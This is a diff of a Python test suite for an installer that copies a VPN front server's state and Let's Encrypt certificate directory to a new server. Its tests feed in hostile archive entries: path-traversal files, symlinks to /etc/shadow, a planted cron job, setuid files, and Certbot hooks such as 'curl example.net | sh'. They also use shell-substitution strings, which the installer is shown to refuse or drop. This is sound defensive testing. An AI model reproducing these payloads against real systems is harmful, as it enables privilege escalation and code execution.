@@ -45,8 +45,8 @@ PAIR = {"decryption": "mlkem768x25519plus.random.600s." + "d" * 40,
         "encryption": "mlkem768x25519plus.random.0rtt." + "e" * 40}
 
 
-def certificate(days: float) -> str:
-    """Самоподписанный сертификат origin-домена, который истекает через days суток."""
+def certificate(days: float, name: str = ORIGIN) -> tuple[str, str]:
+    """Самоподписанный сертификат имени, который истекает через days суток, и его закрытый ключ."""
     import datetime
 
     from cryptography import x509
@@ -55,7 +55,7 @@ def certificate(days: float) -> str:
     from cryptography.x509.oid import NameOID
 
     key = ec.generate_private_key(ec.SECP256R1())
-    subject = x509.Name([x509.NameAttribute(NameOID.COMMON_NAME, ORIGIN)])
+    subject = x509.Name([x509.NameAttribute(NameOID.COMMON_NAME, name)])
     now = datetime.datetime.now(datetime.timezone.utc)
     built = (
         x509.CertificateBuilder()
@@ -65,18 +65,78 @@ def certificate(days: float) -> str:
         .serial_number(x509.random_serial_number())
         .not_valid_before(now - datetime.timedelta(days=30))
         .not_valid_after(now + datetime.timedelta(days=days))
+        .add_extension(x509.SubjectAlternativeName([x509.DNSName(name)]), critical=False)
         .sign(key, hashes.SHA256())
     )
-    return built.public_bytes(serialization.Encoding.PEM).decode("ascii")
+    private = key.private_bytes(
+        serialization.Encoding.PEM, serialization.PrivateFormat.PKCS8, serialization.NoEncryption()
+    )
+    return built.public_bytes(serialization.Encoding.PEM).decode("ascii"), private.decode("ascii")
 
 
 VALID_CERTIFICATE = certificate(60)
+ACCOUNT = "0123456789abcdef0123456789abcdef"
+ACCOUNT_DIR = f"accounts/acme-v02.api.letsencrypt.org/directory/{ACCOUNT}"
+# Файл продления в том виде, в каком его пишет Certbot при получении сертификата
+# способом webroot (роль front, задача «Получение: TLS-сертификат origin-домена»).
+RENEWAL = f"""# renew_before_expiry = 30 days
+version = 2.9.0
+archive_dir = /etc/letsencrypt/archive/{ORIGIN}
+cert = /etc/letsencrypt/live/{ORIGIN}/cert.pem
+privkey = /etc/letsencrypt/live/{ORIGIN}/privkey.pem
+chain = /etc/letsencrypt/live/{ORIGIN}/chain.pem
+fullchain = /etc/letsencrypt/live/{ORIGIN}/fullchain.pem
+
+# Options used in the renewal process
+[renewalparams]
+account = {ACCOUNT}
+authenticator = webroot
+webroot_path = /var/www/html,
+server = https://acme-v02.api.letsencrypt.org/directory
+key_type = ecdsa
+[[webroot_map]]
+{ORIGIN} = /var/www/html
+"""
+# Что остаётся от каталога после сборки заново: только это и ничего больше.
+REBUILT = sorted(
+    ["accounts", "accounts/acme-v02.api.letsencrypt.org", "accounts/acme-v02.api.letsencrypt.org/directory",
+     ACCOUNT_DIR, f"{ACCOUNT_DIR}/meta.json", f"{ACCOUNT_DIR}/private_key.json", f"{ACCOUNT_DIR}/regr.json",
+     "archive", f"archive/{ORIGIN}", "live", f"live/{ORIGIN}", "renewal", f"renewal/{ORIGIN}.conf"]
+    + [f"archive/{ORIGIN}/{kind}1.pem" for kind in ("cert", "chain", "fullchain", "privkey")]
+    + [f"live/{ORIGIN}/{kind}.pem" for kind in ("cert", "chain", "fullchain", "privkey")]
+)
+
+
+def letsencrypt_tree(
+    material: tuple[str, str] = VALID_CERTIFICATE, renewal: str = RENEWAL
+) -> dict[str, str | tuple[str]]:
+    """Каталог Let's Encrypt настоящего сервера: путь -> содержимое файла либо (цель ссылки,)."""
+    cert, key = material
+    tree: dict[str, str | tuple[str]] = {
+        f"{ACCOUNT_DIR}/meta.json": json.dumps({"creation_host": "front", "register_to_eff": None}),
+        f"{ACCOUNT_DIR}/private_key.json": json.dumps({"kty": "EC", "crv": "P-256", "d": "x"}),
+        f"{ACCOUNT_DIR}/regr.json": json.dumps({"body": {}, "uri": "https://acme-v02.api.letsencrypt.org/acme/acct/1"}),
+        f"archive/{ORIGIN}/cert1.pem": cert,
+        f"archive/{ORIGIN}/chain1.pem": cert,
+        f"archive/{ORIGIN}/fullchain1.pem": cert + cert,
+        f"archive/{ORIGIN}/privkey1.pem": key,
+        f"renewal/{ORIGIN}.conf": renewal,
+        # То, что на настоящем сервере есть, но на новый сервер не переносится.
+        "live/README": "This directory contains your keys and certificates.\n",
+        "renewal-hooks/deploy/90-kalimerawg-front": "#!/bin/sh\nsystemctl reload nginx\n",
+    }
+    for kind in ("cert", "chain", "fullchain", "privkey"):
+        tree[f"live/{ORIGIN}/{kind}.pem"] = (f"../../archive/{ORIGIN}/{kind}1.pem",)
+    return tree
 
 
 def letsencrypt_archive(
-    extra: list[tuple[str, str, str]] | None = None, fullchain: str = VALID_CERTIFICATE
+    extra: list[tuple[str, str, str]] | None = None,
+    material: tuple[str, str] = VALID_CERTIFICATE,
+    renewal: str = RENEWAL,
+    without: tuple[str, ...] = (),
 ) -> bytes:
-    """Каталог Let's Encrypt, как его собирает tar: файлы и ссылки live -> archive."""
+    """Каталог Let's Encrypt, как его собирает tar на сервере; extra - что подложил бы чужой."""
     stream = io.BytesIO()
     with tarfile.open(fileobj=stream, mode="w") as bundle:
         def folder(name: str) -> None:
@@ -85,11 +145,12 @@ def letsencrypt_archive(
             item.mode = 0o700
             bundle.addfile(item)
 
-        def regular(name: str, text: str) -> None:
+        def regular(name: str, text: str, mode: int = 0o600) -> None:
             data = text.encode()
             item = tarfile.TarInfo(name)
             item.size = len(data)
-            item.mode = 0o600
+            item.mode = mode
+            item.uid = item.gid = 1000
             bundle.addfile(item, io.BytesIO(data))
 
         def link(name: str, target: str) -> None:
@@ -98,18 +159,30 @@ def letsencrypt_archive(
             item.linkname = target
             bundle.addfile(item)
 
-        for name in (".", "./archive", f"./archive/{ORIGIN}", "./live", f"./live/{ORIGIN}", "./renewal"):
-            folder(name)
-        regular(f"./archive/{ORIGIN}/fullchain1.pem", fullchain)
-        regular(f"./archive/{ORIGIN}/privkey1.pem", "PRIVATE KEY\n")
-        link(f"./live/{ORIGIN}/fullchain.pem", f"../../archive/{ORIGIN}/fullchain1.pem")
-        link(f"./live/{ORIGIN}/privkey.pem", f"../../archive/{ORIGIN}/privkey1.pem")
-        regular(f"./renewal/{ORIGIN}.conf", "version = 2.9.0\n")
+        folder(".")
+        made: set[str] = set()
+        for path, content in letsencrypt_tree(material, renewal).items():
+            if path in without:
+                continue
+            parts = path.split("/")
+            for depth in range(1, len(parts)):
+                parent = "/".join(parts[:depth])
+                if parent not in made:
+                    made.add(parent)
+                    folder(f"./{parent}")
+            if isinstance(content, tuple):
+                link(f"./{path}", content[0])
+            else:
+                regular(f"./{path}", content)
         for kind, name, value in extra or []:
             if kind == "file":
                 regular(name, value)
             elif kind == "link":
                 link(name, value)
+            elif kind == "dir":
+                folder(name)
+            elif kind == "suid":
+                regular(name, value, 0o4755)
             else:
                 item = tarfile.TarInfo(name)
                 item.type = tarfile.FIFOTYPE
@@ -149,33 +222,43 @@ def state_archive(
     return stream.getvalue()
 
 
+def parsed(archive: bytes | None = None, **keywords: object) -> object:
+    return deploy.parse_front_state(state_archive(**keywords) if archive is None else archive, ORIGIN)
+
+
+def members_of(letsencrypt: bytes) -> dict[str, tarfile.TarInfo]:
+    with tarfile.open(fileobj=io.BytesIO(letsencrypt), mode="r:") as bundle:
+        return {member.name: member for member in bundle}
+
+
 class ArchiveTests(unittest.TestCase):
     """Архив пришёл с сервера и попадёт на новый сервер: берётся только ожидаемое."""
 
     def refused(self, archive: bytes) -> str:
         with self.assertRaises(ValueError) as stopped:
-            deploy.parse_front_state(archive)
+            deploy.parse_front_state(archive, ORIGIN)
         return str(stopped.exception)
 
     def test_good_archive_is_read_and_counted(self) -> None:
-        state = deploy.parse_front_state(state_archive())
+        state = parsed()
         self.assertEqual((state.users, state.links), (2, 1), "ссылка удалённого пользователя не считается")
         self.assertEqual(state.pair, PAIR)
         self.assertIsNotNone(state.letsencrypt)
+        self.assertEqual(state.certificate_note, "")
         self.assertEqual(sorted(state.files), ["direct.json", "subscriptions.json", "users.json"])
         # Реестр собран заново из проверенных полей; остальное - как на сервере.
         self.assertEqual(json.loads(state.files["users.json"]), USERS)
         self.assertEqual(json.loads(state.files["subscriptions.json"]), TOKENS)
         # Отпечаток зависит от содержимого, а не от времени сборки архива.
-        self.assertEqual(state.digest, deploy.parse_front_state(state_archive()).digest)
+        self.assertEqual(state.digest, parsed().digest)
         changed = dict(TOKENS, tokens={"phone": "C" * 43})
-        self.assertNotEqual(state.digest,
-                            deploy.parse_front_state(state_archive({"subscriptions.json": changed})).digest)
+        self.assertNotEqual(state.digest, parsed(files={"subscriptions.json": changed}).digest)
 
     def test_server_without_a_certificate_or_a_pair_is_still_copied(self) -> None:
-        state = deploy.parse_front_state(state_archive(pair=None, letsencrypt=None))
+        state = parsed(pair=None, letsencrypt=None)
         self.assertIsNone(state.pair)
         self.assertIsNone(state.letsencrypt)
+        self.assertEqual(state.certificate_note, "")
 
     def test_unexpected_or_broken_content_is_refused(self) -> None:
         self.assertIn("нет реестра", self.refused(state_archive({"users.json": None})))
@@ -191,43 +274,117 @@ class ArchiveTests(unittest.TestCase):
         self.assertIn("некорректный UUID", self.refused(state_archive({"users.json": bad_users})))
         with mock.patch.object(deploy, "FRONT_STATE_MAX_BYTES", 16):
             self.assertIn("больше допустимого", self.refused(state_archive()))
+        with mock.patch.object(deploy, "FRONT_STATE_MAX_MEMBERS", 5):
+            self.assertIn("объектов больше допустимого", self.refused(state_archive()))
 
-    def test_certificate_archive_cannot_write_outside_its_directory(self) -> None:
-        for extra, reason in (
-            ([("file", "../outside", "x")], "выходит за пределы"),
-            ([("file", "/etc/cron.d/x", "x")], "выходит за пределы"),
-            ([("link", "./live/evil", "/etc/shadow")], "ведёт за пределы"),
-            ([("link", "./live/evil", "../../etc/shadow")], "ведёт за пределы"),
-            ([("fifo", "./pipe", "")], "неожиданный объект"),
+    def test_content_made_to_break_the_installer_is_only_refused(self) -> None:
+        # Раньше такой реестр останавливал установщик с TypeError: вместе с ним не
+        # создавалась и копия состояния контроллера.
+        for users in ({"users": 5}, {"schema": 1, "users": [5]}, {"schema": 1, "users": {"a": 1}}):
+            with self.subTest(users=users):
+                self.assertIn("реестр", self.refused(state_archive({"users.json": users})).lower())
+        deep = b"[" * 200000 + b"]" * 200000
+        self.assertIn("не разбирается", self.refused(state_archive({"direct.json": deep})))
+
+    def test_certificate_directory_is_built_anew_from_checked_parts(self) -> None:
+        state = parsed()
+        members = members_of(state.letsencrypt)
+        # Файл README и команды renewal-hooks настоящего сервера в новый архив не идут.
+        self.assertEqual(sorted(members), REBUILT)
+        for name, member in members.items():
+            with self.subTest(name=name):
+                self.assertEqual((member.uid, member.gid, member.uname), (0, 0, "root"))
+                self.assertFalse(member.mode & ~0o777 and not member.issym())
+        self.assertEqual(members[f"archive/{ORIGIN}/privkey1.pem"].mode, 0o600)
+        self.assertEqual(members[f"{ACCOUNT_DIR}/private_key.json"].mode, 0o400)
+        self.assertEqual(members[f"live/{ORIGIN}/fullchain.pem"].linkname, f"../../archive/{ORIGIN}/fullchain1.pem")
+        with tarfile.open(fileobj=io.BytesIO(state.letsencrypt), mode="r:") as bundle:
+            renewal = bundle.extractfile(f"renewal/{ORIGIN}.conf").read().decode()
+            chain = bundle.extractfile(f"archive/{ORIGIN}/fullchain1.pem").read().decode()
+            key = bundle.extractfile(f"archive/{ORIGIN}/privkey1.pem").read().decode()
+        # Настройки продления - только известные строки, без комментариев.
+        self.assertEqual(renewal, "\n".join(
+            line for line in RENEWAL.splitlines() if line and not line.startswith("#")) + "\n")
+        self.assertEqual((chain, key), (VALID_CERTIFICATE[0] * 2, VALID_CERTIFICATE[1]))
+        # Тот же каталог даёт тот же архив: отпечаток копии не меняется без причины.
+        self.assertEqual(state.letsencrypt, parsed().letsencrypt)
+
+    def test_nothing_a_stranger_planted_reaches_the_new_server(self) -> None:
+        # Сам архив с сервера на новый сервер не идёт, поэтому всё, чего установщик
+        # не ждёт, просто не попадает в собранный заново каталог: чужие команды
+        # Certbot, ссылки наружу и через другую ссылку, особые файлы, права setuid.
+        for extra in (
+            [("file", "../outside", "x"), ("file", "/etc/cron.d/x", "x")],
+            [("link", "./live/evil", "/etc/shadow"), ("link", "./live/evil2", "../../etc/shadow")],
+            [("dir", "./deep", ""), ("link", "./deep/s", ".."), ("link", "./l2", "deep/s/../../etc/cron.d"),
+             ("file", "./l2/job", "* * * * * root id\n")],
+            [("fifo", "./pipe", ""), ("suid", "./renewal/tool", "x")],
+            [("file", "./renewal-hooks/pre/own", "#!/bin/sh\nid\n"), ("file", "./cli.ini", "pre-hook = id\n")],
+            [("file", "./renewal/other.example.com.conf", "pre_hook = id\n"),
+             ("file", "./archive/other.example.com/privkey1.pem", "x")],
+            [("file", f"./{ACCOUNT_DIR}/extra.json", "{}"), ("file", f"./archive/{ORIGIN}/privkey1.pem.sh", "x")],
         ):
             with self.subTest(extra=extra):
-                message = self.refused(state_archive(letsencrypt=letsencrypt_archive(extra)))
-                self.assertIn("каталог Let's Encrypt", message)
-                self.assertIn(reason, message)
-        self.assertIn("не читается", self.refused(state_archive(letsencrypt=b"garbage")))
+                state = parsed(letsencrypt=letsencrypt_archive(extra))
+                self.assertEqual(sorted(members_of(state.letsencrypt)), REBUILT)
+
+    def test_certificate_that_cannot_be_trusted_is_left_behind_with_a_reason(self) -> None:
+        # Копия при этом принимается: пользователи и ссылки переносятся, а новый
+        # сервер получает новый сертификат, как при первой установке.
+        other = certificate(60)
+        for keywords, reason in (
+            # Certbot выполняет команды из файла продления от root.
+            ({"renewal": RENEWAL + "pre_hook = curl example.net | sh\n"}, "которой установщик не ждёт (pre_hook)"),
+            ({"renewal": RENEWAL.replace("authenticator = webroot", "authenticator = manual")},
+             "которой установщик не ждёт (authenticator)"),
+            ({"renewal": RENEWAL.replace(f"archive/{ORIGIN}", "archive/../../root")}, "которой установщик не ждёт"),
+            ({"renewal": RENEWAL.replace("acme-v02.api.letsencrypt.org", "acme.example.net")},
+             "которой установщик не ждёт (server)"),
+            ({"renewal": "version = 2.9.0\n"}, "настройки продления неполны"),
+            ({"without": (f"renewal/{ORIGIN}.conf",)}, "нет настроек продления"),
+            ({"without": (f"{ACCOUNT_DIR}/regr.json",)}, "нет учётной записи Let's Encrypt"),
+            ({"without": (f"archive/{ORIGIN}/chain1.pem",)}, "нет файла действующего выпуска"),
+            ({"without": (f"live/{ORIGIN}/privkey.pem",)}, f"нет ссылки live/{ORIGIN}/privkey.pem"),
+            ({"material": (VALID_CERTIFICATE[0], other[1])}, "закрытый ключ не подходит к сертификату"),
+            ({"material": ("CERTIFICATE\n", VALID_CERTIFICATE[1])}, "не разбирается"),
+            ({"material": certificate(60, "other.example.com")}, "выпущен не на origin-домен"),
+            ({"extra": [("link", f"./live/{ORIGIN}/cert.pem", "../../../etc/ssl/certs/ca.pem")]},
+             f"нет ссылки live/{ORIGIN}/cert.pem"),
+        ):
+            with self.subTest(reason=reason):
+                state = parsed(letsencrypt=letsencrypt_archive(**keywords))
+                self.assertIsNone(state.letsencrypt)
+                self.assertIn(reason, state.certificate_note)
+                self.assertEqual(state.users, 2)
+                usable, text = deploy.front_certificate_note(state, ORIGIN)
+                self.assertFalse(usable)
+                self.assertIn("сертификат не переносится (", text)
+                self.assertIn("новый сервер получит новый", text)
+        state = parsed(letsencrypt=b"garbage")
+        self.assertIn("архив не читается", state.certificate_note)
+        # Имя строки с управляющими знаками печатается без них.
+        state = parsed(letsencrypt=letsencrypt_archive(renewal=RENEWAL + "pre\x1b[31m_hook = id\n"))
+        self.assertNotIn("\x1b", state.certificate_note)
 
     def test_certificate_that_expired_is_not_carried_to_the_new_server(self) -> None:
         # Иначе новый сервер начал бы работу с сертификатом, которому CDN не поверит.
         import time
 
         def note(**keywords: object) -> tuple[bool, str]:
-            return deploy.front_certificate_note(deploy.parse_front_state(state_archive(**keywords)), ORIGIN)
+            return deploy.front_certificate_note(parsed(**keywords), ORIGIN)
 
         usable, text = note()
         self.assertTrue(usable)
         day = time.strftime("%Y-%m-%d", time.gmtime(time.time() + 60 * 86400))
         self.assertEqual(text, f"сертификат действует до {day}")
         for days in (-3, 0.5):
-            usable, text = note(letsencrypt=letsencrypt_archive(fullchain=certificate(days)))
+            usable, text = note(letsencrypt=letsencrypt_archive(material=certificate(days)))
             self.assertFalse(usable)
             self.assertIn("сертификат истёк или истекает", text)
             self.assertIn("новый сервер получит новый", text)
         self.assertEqual(note(letsencrypt=None), (False, "сертификата нет, новый сервер получит новый"))
-        self.assertEqual(note(letsencrypt=letsencrypt_archive(fullchain="CERTIFICATE\n")),
-                         (False, "сертификат не читается, новый сервер получит новый"))
         # Сертификат другого имени к origin-домену не относится.
-        state = deploy.parse_front_state(state_archive())
-        self.assertIsNone(deploy.front_certificate_expiry(state.letsencrypt, "other.example.com"))
+        self.assertIsNone(deploy.front_certificate_expiry(parsed().letsencrypt, "other.example.com"))
 
 
 class FrontCase(InstallerCase):
@@ -332,6 +489,65 @@ class CopyTests(FrontCase):
         self.assertIn("сервер пропущен в этом запуске", output)
         self.assertEqual(stored.read_bytes(), before)
 
+    def test_previous_copy_stays_next_to_the_new_one(self) -> None:
+        self.copy(state_archive())
+        stored, status_path = deploy.front_state_location(self.state_root)
+        first = (stored.read_bytes(), status_path.read_bytes())
+        one_user = {"schema": 1, "users": USERS["users"][:1]}
+        _result, output = self.copy(state_archive({"users.json": one_user}))
+        self.assertIn("Пользователей стало меньше: было 2", output)
+        previous = (stored.with_name("state.previous.vault").read_bytes(),
+                    status_path.with_name("status.previous.json").read_bytes())
+        self.assertEqual(previous, first)
+        self.assertEqual(deploy.front_state_status(self.state_root)["users"], 1)
+
+    def test_server_that_lost_its_users_does_not_replace_the_copy(self) -> None:
+        # Сервер без пользователей и без копии: копировать нечего, и это не неисправность.
+        empty = {"schema": 1, "users": []}
+        result, output = self.copy(state_archive({"users.json": empty}))
+        self.assertIs(result, True)
+        self.assertIn("На FRONT нет VLESS-пользователей: копия состояния не нужна", output)
+        self.assertIsNone(deploy.front_state_status(self.state_root))
+        self.assertEqual((self.report_dir / "front-state").read_text(encoding="utf-8").split("\t")[2:4], ["0", "0"])
+        # В копии пользователи есть, а сервер вдруг пуст: копия остаётся.
+        self.copy(state_archive())
+        stored, _status = deploy.front_state_location(self.state_root)
+        before = stored.read_bytes()
+        result, output = self.copy(state_archive({"users.json": empty}))
+        self.assertIs(result, False)
+        self.assertIn("на сервере нет VLESS-пользователей, а в копии их 2", output)
+        self.assertEqual(stored.read_bytes(), before)
+
+    def test_content_made_to_break_the_installer_does_not_stop_it(self) -> None:
+        self.copy(state_archive())
+        stored, _status = deploy.front_state_location(self.state_root)
+        before = stored.read_bytes()
+        for files in ({"users.json": {"users": 5}}, {"direct.json": b"[" * 200000 + b"]" * 200000}):
+            result, output = self.copy(state_archive(files))
+            self.assertIs(result, False)
+            self.assertIn("Прежняя копия сохранена", output)
+        with mock.patch.object(deploy, "parse_front_state", side_effect=MemoryError()):
+            result, output = self.copy(state_archive())
+        self.assertIs(result, False)
+        self.assertIn("архив не прошёл проверку (MemoryError)", output)
+        self.assertEqual(stored.read_bytes(), before)
+
+    def test_archive_is_measured_before_it_is_read(self) -> None:
+        def run(argv: list[str], **_keywords: object) -> subprocess.CompletedProcess:
+            directory = json.loads(argv[argv.index("-e") + 1])["front_state_output_dir"]
+            (Path(directory) / "front-state.tgz").write_bytes(b"x" * 64)
+            return subprocess.CompletedProcess(argv, 0, "", "")
+
+        with mock.patch.object(deploy.SESSION, "run", side_effect=run) as started, \
+                mock.patch.object(deploy.shutil, "which", return_value="/usr/bin/ansible-playbook"):
+            self.assertEqual(deploy.fetch_front_state(ROOT, self.production, self.vault_password), b"x" * 64)
+            with mock.patch.object(deploy, "FRONT_STATE_MAX_BYTES", 16):
+                self.assertIsNone(deploy.fetch_front_state(ROOT, self.production, self.vault_password))
+        # Долгая программа идёт под присмотром сеанса deploy; пароль Vault - файлом.
+        argv = started.call_args.args[0]
+        self.assertIn("--vault-password-file", argv)
+        self.assertTrue(argv[argv.index("-i") + 1].endswith("hosts.yml"))
+
     def test_cascade_without_front_has_nothing_to_copy(self) -> None:
         deploy.yaml_write(self.front_path, {"awg_node_role": "front"})
         self.assertEqual(self.copy(state_archive()), (None, ""))
@@ -352,7 +568,7 @@ class CopyTests(FrontCase):
         self.assertLess(body.index("copy_front_state("), body.index("controller_backup.build_archive("))
 
     def test_copy_is_unpacked_for_the_role(self) -> None:
-        state = deploy.parse_front_state(state_archive())
+        state = parsed()
         target = self.root / "unpacked"
         target.mkdir()
         deploy.unpack_front_state(state, target)
@@ -488,7 +704,7 @@ class RestoreTests(RestoreCase):
         self.assertIn("    argv.extend(front_restore_arguments())\n", runner)
 
     def test_expired_certificate_stays_in_the_copy_and_off_the_new_server(self) -> None:
-        self.copy(state_archive(letsencrypt=letsencrypt_archive(fullchain=certificate(-2))))
+        self.copy(state_archive(letsencrypt=letsencrypt_archive(material=certificate(-2))))
         self.restore()
         text = " ".join(self.panel.call_args.args[1])
         self.assertIn("сертификат истёк или истекает", text)
@@ -629,9 +845,11 @@ class CdnTests(RestoreCase):
 
     def settle(self, statuses: dict[str, object], wait: int = 0) -> tuple[bool, str]:
         asked: list[str] = []
+        self.addresses: list[str] = []
 
-        def status(url: str, timeout: float = 10.0) -> object:
+        def status(url: str, timeout: float = 10.0, address: str = "") -> object:
             asked.append(url)
+            self.addresses.append(address)
             value = statuses[url.split("/")[2]]
             return value.pop(0) if isinstance(value, list) and len(value) > 1 else (
                 value[0] if isinstance(value, list) else value)
@@ -655,6 +873,10 @@ class CdnTests(RestoreCase):
         self.assertIn("проверка через CDN снова обязательна", output)
         # Один и тот же запрос на некэшируемый путь XHTTP: напрямую и через CDN.
         self.assertEqual(self.asked, [f"https://{ORIGIN}/Path123", f"https://{CDN}/Path123"])
+        # Прямой запрос идёт на адрес нового сервера, что бы ни помнил резолвер;
+        # запрос через CDN - по имени.
+        self.assertEqual(self.addresses, [NEW, ""])
+        self.assertNotIn("front_retired_public_ipv4s", deploy.load_yaml(self.entry_path))
 
     def test_cdn_on_the_old_address_keeps_the_restored_state(self) -> None:
         result, output = self.settle({ORIGIN: 400, CDN: 504})
@@ -694,8 +916,40 @@ class CdnTests(RestoreCase):
         tail = source[source.index("if front_restored(production) and settle_restored_front(production, "
                                    "FRONT_CDN_WAIT_SECONDS):"):]
         self.assertLess(tail.index('"playbooks/front.yml", final_variables)'), tail.index("except KeyboardInterrupt:"))
-        # Обычный запуск после восстановления сам проверяет CDN, но не ждёт его.
-        self.assertIn("        if not args.restore_front:\n            settle_restored_front(production)\n", source)
+        # Обычный запуск после восстановления сам проверяет CDN, но не ждёт его, и
+        # только когда применение, начатое восстановлением, дошло до конца.
+        self.assertIn("        if not args.restore_front and not front_restore_unfinished(state_root):\n"
+                      "            settle_restored_front(production)\n", source)
+
+    def test_interrupted_restore_keeps_taking_the_copy(self) -> None:
+        # Применение остановилось до роли front: на новом сервере ничего нет. Раньше
+        # следующий запуск сразу возвращал FRONT без CDN к обычному состоянию, роль
+        # копию уже не получала и создавала новых пользователей, а копия на ENTRY
+        # затем заменялась пустым состоянием нового сервера.
+        self.assertTrue(deploy.front_restore_unfinished(self.state_root))
+        self.assertFalse(deploy.front_restore_unfinished(None))
+        # Запуск, применивший восстановление целиком, снимает отметку.
+        deploy.forget_replacement(self.state_root)
+        self.assertFalse(deploy.front_restore_unfinished(self.state_root))
+        # Отметка замены EXIT к FRONT не относится.
+        deploy.remember_replacement(self.state_root, self.production, slot="standby", host="exit-standby-managed")
+        self.assertFalse(deploy.front_restore_unfinished(self.state_root))
+
+    def test_second_restore_remembers_every_address_it_retired(self) -> None:
+        # Новый сервер не ответил, восстановление повторено на третьем: правило
+        # самого первого адреса на ENTRY тоже должно быть убрано.
+        third = "203.0.113.71"
+        self.assertEqual(deploy.load_yaml(self.entry_path)["front_retired_public_ipv4s"], [OLD])
+        self.assertTrue(self.restore(address=third, resolved=(third,), silent=(NEW,)))
+        entry = deploy.load_yaml(self.entry_path)
+        self.assertEqual((entry["front_public_ipv4"], entry["front_previous_public_ipv4"]), (third, NEW))
+        self.assertEqual(entry["front_retired_public_ipv4s"], [OLD, NEW])
+        tasks = yaml.safe_load((ROOT / "roles/security/tasks/main.yml").read_text(encoding="utf-8"))
+        task = next(item for item in tasks
+                    if item.get("name") == "Удаление доступа прежних адресов FRONT после восстановления")
+        self.assertEqual(task["loop"], "{{ front_retired_public_ipv4s | default([]) }}")
+        self.assertIs(task["community.general.ufw"]["delete"], True)
+        self.assertIn("item != front_public_ipv4 | default('')", task["when"])
 
 
 class WiringTests(unittest.TestCase):
@@ -779,6 +1033,67 @@ class WiringTests(unittest.TestCase):
             self.assertIn(text, body)
 
 
+class ReportRowTests(unittest.TestCase):
+    """Строка cascade-check о копии: настоящий bash на сформированном шаблоне."""
+
+    def setUp(self) -> None:
+        import test_controller_backup
+
+        self.helpers = test_controller_backup
+        self.bash = test_controller_backup.bash_path()
+        directory = tempfile.TemporaryDirectory()
+        self.addCleanup(directory.cleanup)
+        self.dir = Path(directory.name)
+
+    def row(self, line: str | None, **variables: object) -> str:
+        values = {
+            "awg_node_role": "entry", "runtime_secrets_enabled": True, "front_relay_enabled": True,
+            "runtime_secrets_controller_vault_password_path": "/root/.config/awg-iac/production-vault.pass",
+            "awg_controller_backup_dir": str(self.dir), **variables,
+        }
+        if line is not None:
+            (self.dir / "front-state").write_text(line + "\n", encoding="utf-8")
+        script = self.dir / "kalimera-report"
+        script.write_text(self.helpers.render(self.helpers.REPORT, **values), encoding="utf-8")
+        result = subprocess.run([self.bash, "-c", f"source {script}\ncheck_front_copy\n"],
+                                capture_output=True, text=True, timeout=30, check=False)
+        self.assertEqual(result.returncode, 0, result.stderr)
+        return result.stdout
+
+    @staticmethod
+    def line(age_days: float = 0, users: object = 2, links: object = 1) -> str:
+        import time
+
+        return "\t".join((str(int(time.time() - age_days * 86400)), "2026-12-21 06:41 UTC", str(users),
+                          str(links), "a" * 64))
+
+    def test_fresh_copy_is_ok_and_says_what_it_holds(self) -> None:
+        self.assertEqual(
+            self.row(self.line()),
+            "ENTRY\tOK\tкопия состояния FRONT на ENTRY сверена\t2026-12-21 06:41 UTC: пользователей 2, "
+            "ссылок подписки 1\t\t\n",
+        )
+
+    def test_missing_or_stale_copy_is_a_warning_with_the_command(self) -> None:
+        output = self.row(None)
+        self.assertTrue(output.startswith("ENTRY\tWARN\tкопии состояния FRONT на ENTRY нет\t\t"), output)
+        self.assertIn("на ENTRY: controller-backup", output)
+        output = self.row(self.line(age_days=4))
+        self.assertIn("\tWARN\tкопия состояния FRONT на ENTRY устарела\t2026-12-21 06:41 UTC\t", output)
+        # Файл с мусором вместо времени - то же, что отсутствие копии.
+        self.assertIn("копии состояния FRONT на ENTRY нет", self.row("$(id)\tx\t1\t1\tz"))
+
+    def test_no_row_without_front_or_without_a_local_controller(self) -> None:
+        self.assertEqual(self.row(None, front_relay_enabled=False), "")
+        self.assertEqual(self.row(None, runtime_secrets_controller_vault_password_path=""), "")
+
+    def test_text_of_the_status_file_is_never_executed(self) -> None:
+        marker = self.dir / "executed"
+        output = self.row(self.line(users=f"$(touch {marker})", links="`id`"))
+        self.assertFalse(marker.exists())
+        self.assertIn(f"пользователей $(touch {marker}), ссылок подписки `id`", output)
+
+
 ANSIBLE_PLAYBOOK = shutil.which("ansible-playbook") or next(
     (str(candidate) for candidate in [Path(sys.executable).with_name("ansible-playbook")] if candidate.is_file()), "")
 
@@ -841,14 +1156,20 @@ class RealAnsibleTests(unittest.TestCase):
         (self.old / "xray" / "subscriptions.json").write_text(json.dumps(TOKENS), encoding="utf-8")
         (self.old / "xray" / "vless-decryption").write_text(PAIR["decryption"] + "\n", encoding="utf-8")
         (self.old / "xray" / "vless-encryption").write_text(PAIR["encryption"] + "\n", encoding="utf-8")
-        archive_dir = self.old / "letsencrypt" / "archive" / ORIGIN
-        live_dir = self.old / "letsencrypt" / "live" / ORIGIN
-        archive_dir.mkdir(parents=True)
-        live_dir.mkdir(parents=True)
-        (archive_dir / "fullchain1.pem").write_text("CERTIFICATE\n", encoding="utf-8")
-        (archive_dir / "privkey1.pem").write_text("PRIVATE KEY\n", encoding="utf-8")
-        os.symlink(f"../../archive/{ORIGIN}/fullchain1.pem", live_dir / "fullchain.pem")
-        os.symlink(f"../../archive/{ORIGIN}/privkey1.pem", live_dir / "privkey.pem")
+        for path, content in letsencrypt_tree().items():
+            target = self.old / "letsencrypt" / path
+            target.parent.mkdir(parents=True, exist_ok=True)
+            if isinstance(content, tuple):
+                os.symlink(content[0], target)
+            else:
+                target.write_text(content, encoding="utf-8")
+        # Прежний сервер мог быть в чужих руках: команда для Certbot и ссылка наружу.
+        outside = self.work / "outside"
+        outside.mkdir()
+        hook = self.old / "letsencrypt" / "renewal-hooks" / "pre" / "own"
+        hook.parent.mkdir(parents=True)
+        hook.write_text("#!/bin/sh\nid\n", encoding="utf-8")
+        os.symlink(str(outside), self.old / "letsencrypt" / "out")
 
         output = self.work / "fetched"
         output.mkdir()
@@ -858,10 +1179,11 @@ class RealAnsibleTests(unittest.TestCase):
             front_state_archive_path=str(self.work / "front-state.tgz")))
         self.assertFalse((self.work / "front-state.tgz").exists(), "временный архив на сервере удалён")
         self.assertEqual(list(self.work.glob("kalimera-front-state.*")), [], "каталог сборки удалён")
-        state = deploy.parse_front_state((output / "front-state.tgz").read_bytes())
+        state = deploy.parse_front_state((output / "front-state.tgz").read_bytes(), ORIGIN)
         self.assertEqual((state.users, state.links), (2, 1))
         self.assertEqual(state.pair, PAIR)
         self.assertEqual(sorted(state.files), ["subscriptions.json", "users.json"])
+        self.assertEqual(state.certificate_note, "")
 
         # Новый сервер: на нём уже есть свой файл правок - копия его не заменяет.
         unpacked = self.work / "unpacked"
